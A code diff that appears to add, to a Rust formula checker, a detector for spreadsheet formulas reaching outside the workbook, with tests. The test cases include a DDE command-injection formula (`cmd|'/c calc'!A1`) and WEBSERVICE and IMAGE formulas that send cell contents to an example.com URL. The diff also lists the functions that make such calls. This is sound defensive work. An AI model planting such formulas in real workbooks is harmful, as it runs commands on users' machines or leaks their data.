@@ -337,6 +337,80 @@ pub fn check_formula(formula: &str) -> Result<()> {
     Ok(())
 }
 
+/// Functions that fetch from, send to or open what lies outside the
+/// workbook when Excel calculates the formula or its cell is clicked.
+const OUTSIDE_FUNCTIONS: [&str; 6] = [
+    "WEBSERVICE",
+    "IMAGE",
+    "RTD",
+    "HYPERLINK",
+    "CALL",
+    "REGISTER.ID",
+];
+
+/// What the formula text (without its leading `=`) reaches outside the
+/// workbook, if anything: another workbook, a DDE link or a function that
+/// fetches, sends or opens. `None` for a formula that stays in the workbook.
+pub fn external_reference(formula: &str) -> Option<String> {
+    let mut index = 0;
+    while let Some(c) = formula[index..].chars().next() {
+        match c {
+            '"' => index = literal_end(formula, index, c)?,
+            '\'' => {
+                let end = literal_end(formula, index, c)?;
+                let name = &formula[index + 1..end - 1];
+                // No sheet name holds these; a path or a workbook does.
+                if formula[end..].starts_with('!') && name.contains(['[', ']', '\\', '/', ':']) {
+                    return Some(format!("another workbook ('{name}')"));
+                }
+                index = end;
+            }
+            '[' => {
+                let mut depth = 0;
+                let mut end = formula.len();
+                for (offset, ch) in formula[index..].char_indices() {
+                    match ch {
+                        '[' => depth += 1,
+                        ']' => {
+                            depth -= 1;
+                            if depth == 0 {
+                                end = index + offset + 1;
+                                break;
+                            }
+                        }
+                        _ => {}
+                    }
+                }
+                // [1]Sheet1!A1 and [book.xlsx]Sheet1!A1 name a workbook;
+                // Table1[Column] and [Column] do not go on to a sheet.
+                let sheet = formula[end..]
+                    .find(|ch: char| !(ch.is_alphanumeric() || matches!(ch, '_' | '.')))
+                    .map_or(formula.len(), |offset| end + offset);
+                if formula[sheet..].starts_with('!') {
+                    return Some(format!("another workbook ({})", &formula[index..end]));
+                }
+                index = end;
+            }
+            '|' => return Some("a DDE link (|)".to_owned()),
+            c if c.is_alphabetic() || c == '_' || c == '\\' => {
+                let length = formula[index..]
+                    .char_indices()
+                    .find(|(_, ch)| !(ch.is_alphanumeric() || matches!(ch, '_' | '.' | '\\')))
+                    .map_or(formula.len() - index, |(offset, _)| offset);
+                let name = &formula[index..index + length];
+                index += length;
+                let upper = name.to_ascii_uppercase();
+                let bare = upper.trim_start_matches("_XLFN.");
+                if formula[index..].starts_with('(') && OUTSIDE_FUNCTIONS.contains(&bare) {
+                    return Some(format!("the function {bare}"));
+                }
+            }
+            c => index += c.len_utf8(),
+        }
+    }
+    None
+}
+
 fn check_function(name: &str) -> Result<()> {
     let upper = name.to_ascii_uppercase();
     let prefixed = upper.starts_with("_XLFN.");
@@ -541,6 +615,36 @@ mod tests {
         ] {
             let error = check_formula(formula).unwrap_err().to_string();
             assert!(error.contains(message), "{formula}: {error}");
+        }
+    }
+
+    #[test]
+    fn formulas_reaching_outside_the_workbook_are_told_from_those_inside() {
+        for formula in [
+            "SUM(A1:A3)*2",
+            "'My Sheet'!B2&\"http://example.com/[x]y!z|w\"",
+            "_xlfn.XLOOKUP(A1,Table1[[#This Row],[Key]],C:C)",
+            "SUM(Table1[Amount])*[Rate]",
+            "IMAGES!A1+RTD_1",
+        ] {
+            assert_eq!(external_reference(formula), None, "{formula}");
+        }
+        for (formula, found) in [
+            ("[1]Other!A1+1", "another workbook ([1])"),
+            ("SUM([Book2.xlsx]Sheet1!A:A)", "another workbook"),
+            ("'C:\\share\\[Book2.xlsx]Sheet1'!A1", "another workbook"),
+            ("'\\\\host\\share\\book.xlsx'!Total", "another workbook"),
+            ("'https://example.com/[b.xlsx]S'!A1", "another workbook"),
+            ("cmd|'/c calc'!A1", "DDE"),
+            ("WEBSERVICE(\"http://example.com/?\"&A1)", "WEBSERVICE"),
+            ("_xlfn.webservice(A1)", "WEBSERVICE"),
+            ("_xlfn.IMAGE(\"http://example.com/\"&A1)", "IMAGE"),
+            ("IF(A1,HYPERLINK(B1,\"x\"),0)", "HYPERLINK"),
+            ("RTD(\"p\",,A1)", "RTD"),
+            ("CALL(\"k\",\"f\",\"J\")", "CALL"),
+        ] {
+            let reached = external_reference(formula).unwrap_or_else(|| panic!("{formula}"));
+            assert!(reached.contains(found), "{formula}: {reached}");
         }
     }
 
